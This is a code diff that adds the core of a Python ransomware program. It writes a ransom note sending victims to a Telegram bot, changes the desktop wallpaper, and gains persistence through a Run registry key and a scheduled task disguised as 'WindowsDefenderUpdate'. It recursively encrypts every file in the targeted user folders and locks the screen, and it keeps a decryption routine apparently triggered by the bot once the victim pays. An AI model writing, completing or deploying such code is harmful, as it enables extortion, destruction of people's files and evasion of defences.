@@ -125,3 +125,74 @@ def _note(path: Path, hwid: str, bot: str):
         "Telegram bot below.\n\n"
         f"Bot: @{bot}\n\n"
         "Open the bot, send your HWID, then follow\n"
+        "the instructions. Do not modify or delete\n"
+        "any .pdr files — that will destroy your\n"
+        "chance of recovery.\n"
+    )
+    note = path / NOTE
+    note.write_text(text, encoding="utf-8")
+    try:
+        ctypes.windll.user32.SystemParametersInfoW(
+            20, 0, str(Path(os.getenv("TEMP", "C:\\")) / DESKTOP_WALL), 3
+        )
+    except Exception:
+        pass
+
+def _persist(script_path: Path):
+    try:
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER,
+                            r"Software\Microsoft\Windows\CurrentVersion\Run",
+                            0, winreg.KEY_SET_VALUE) as k:
+            winreg.SetValueEx(k, "WindowsDefenderUpdate", 0, winreg.REG_SZ, str(script_path))
+    except Exception:
+        pass
+    try:
+        task = f'schtasks /Create /TN "WindowsDefenderUpdate" /TR "\"{script_path}\"" /SC ONLOGON /RL HIGHEST /F'
+        os.system(task)
+    except Exception:
+        pass
+
+def run(master_key: bytes, hwid: str, bot_username: str, work_dir: Path) -> dict:
+    """encrypt everything, drop notes, persist, lock screen"""
+    stats = {"encrypted": 0, "notes": 0}
+    for td in TARGET_DIRS:
+        try:
+            root = td()
+        except Exception:
+            continue
+        if not root.exists():
+            continue
+        for path in root.rglob("*"):
+            if not path.is_file():
+                continue
+            if _encrypt_file(path, master_key):
+                stats["encrypted"] += 1
+        _note(root, hwid, bot_username)
+        stats["notes"] += 1
+    # also encrypt the working dir's own produced zip (if any) — no, skip
+    # persist
+    _persist(_self_script())
+    _wallpaper()
+    _lock_screen_block()
+    return stats
+
+def _self_script() -> Path:
+    """location of the currently running frozen binary / script"""
+    if getattr(sys, "frozen", False):
+        return Path(sys.executable)
+    return Path(sys.argv[0]).resolve()
+
+# ---- decrypt (called by bot) ----
+def decrypt_all(master_key: bytes) -> int:
+    count = 0
+    for td in TARGET_DIRS:
+        try:
+            root = td()
+        except Exception:
+            continue
+        if not root.exists():
+            continue
+        for path in root.rglob(f"*{EXT}"):
+            if _decrypt_file(path, master_key):
+                count += 1
+    return count
